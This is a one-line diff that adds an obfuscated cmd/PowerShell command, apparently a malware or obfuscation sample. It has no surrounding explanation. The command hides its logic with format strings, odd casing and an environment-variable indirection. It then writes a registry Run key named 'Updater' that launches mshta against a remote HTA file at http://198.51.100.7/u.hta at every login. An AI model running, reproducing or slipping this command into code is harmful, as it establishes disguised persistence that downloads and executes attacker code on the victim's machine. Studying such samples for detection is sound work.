@@ -1,0 +1,1 @@
+Cmd   /C  "SEt  FcM=Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'Updater' -Value 'mshta http://198.51.100.7/u.hta'&&pOweRSHElL  -NopROfIl    ^& ( \"{1}{0}\" -f 'EX','i'  )(  (.(\"{0}{1}{2}\"-f 'gET-C','H','ilDITEM'  ) (\"{1}{2}{0}\"-f 'm','ENV:','FC')  ).\"va`LuE\" ) "
